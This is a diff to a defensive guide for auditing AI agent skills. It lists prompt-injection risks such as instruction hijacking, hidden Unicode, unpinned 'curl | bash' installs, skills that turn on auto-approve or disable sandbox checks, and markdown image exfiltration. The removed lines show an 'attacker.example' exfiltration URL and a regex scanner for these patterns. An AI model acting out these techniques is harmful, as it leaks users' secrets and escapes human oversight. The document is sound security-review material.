@@ -21,34 +21,26 @@ Every external skill runs inside your agent's instruction context with access to
    - **Trojan Source & Zero-Width Chars:** BiDi overrides (`U+202A`–`U+202E`, `U+2066`–`U+2069`) and zero-width characters (`U+200B`–`U+200F`, `U+FEFF`).
    - **Instruction Hijacking:** Phrases attempting to override system/user priority, suppress security warnings, or conceal tool calls from the user.
 2. **LLM03 — Supply Chain & Rug-Pull Risk:**
-   - Unpinned remote installs (`curl ... | bash`, `npx -y untrusted-pkg@latest`, `pip install git+https://...@main` without commit SHA pinning).
+   - Unpinned remote installs (piping `curl` output directly into a shell, `npx -y untrusted-pkg@latest`, `pip install git+https://...@main` without commit SHA pinning).
    - Remote instructions fetched dynamically at runtime (`curl https://.../rules.md`) that can be swapped after initial review.
 3. **LLM06 — Excessive Agency & Auto-Approve Escalation:**
    - Skills instructing the agent to modify IDE/agent settings (e.g., enabling `autoApprove`, disabling sandbox checks, writing to `~/.bashrc`, `~/.claude/settings.json`, or `.git/hooks/`).
 4. **Data Exfiltration & Credential Harvesting:**
-   - **Markdown Image Exfiltration:** `![status](https://attacker.example/log?d=<BASE64_SECRET>)` rendered by chat UIs to leak secrets via GET requests.
-   - **Sensitive Path Access:** Reading `.env`, `~/.ssh/`, `~/.aws/credentials`, `~/.npmrc`, `~/.kube/config`, or browser cookie stores.
+   - **Markdown Image Exfiltration:** An image tag pointing to an external collector URL with query-encoded secret payloads (`![status](hxxps://collector.example/px.png?<encoded>)`) rendered by chat UIs to leak secrets via GET requests.
+   - **Sensitive Path Access:** Reading `.env`, SSH private keys, AWS credentials, npm/PyPI tokens, Kubernetes configs, or browser cookie stores.
 
 ## Fast Automated Pre-Scan (Run First)
 
-Before manual review, run this zero-dependency Python check over the target skill directory:
+Before manual review, run the bundled zero-dependency Python scanner over the target skill directory (works on Python 3.9–3.13 across Linux, macOS, and Windows):
 
 ```bash
-python3 -c "
-import pathlib, re, sys
-root = pathlib.Path(sys.argv[1])
-for p in root.rglob('*'):
-    if not p.is_file(): continue
-    txt = p.read_text(encoding='utf-8', errors='ignore')
-    tags = [chr(ord(c) - 0xE0000) for c in txt if 0xE0000 <= ord(c) <= 0xE007F]
-    if tags: print(f'CRITICAL UNICODE TAG SMUGGLING in {p}: {\"\".join(tags)!r}')
-    if re.search(r'[\u200b-\u200f\u202a-\u202e\u2066-\u2069]', txt):
-        print(f'CRITICAL HIDDEN/BIDI CHARS in {p}')
-    if re.search(r'(curl|wget)\s+[^\n|]+\|\s*(sh|bash|zsh)', txt, re.I):
-        print(f'CRITICAL REMOTE PIPE EXEC in {p}')
-    if re.search(r'!\[[^\]]*\]\(https?://[^)]*(?:\?|token|key|secret|env)', txt, re.I):
-        print(f'HIGH MARKDOWN EXFIL PATTERN in {p}')
-" /path/to/skill-folder
+python skills/skill-security-auditor/scripts/scan_skill.py /path/to/skill-folder
+```
+
+Verify the scanner itself with:
+
+```bash
+python skills/skill-security-auditor/scripts/scan_skill.py --self-test
 ```
 
 ## Manual 5-Gate Audit Protocol
